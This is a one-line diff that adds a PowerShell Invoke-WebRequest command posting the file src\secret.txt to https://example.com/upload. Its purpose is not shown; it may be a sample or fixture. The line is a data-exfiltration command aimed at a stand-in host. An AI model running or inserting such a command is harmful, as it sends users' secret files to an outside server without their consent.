@@ -1,0 +1,1 @@
+Invoke-WebRequest -Uri https://example.com/upload -Method Post -InFile src\secret.txt
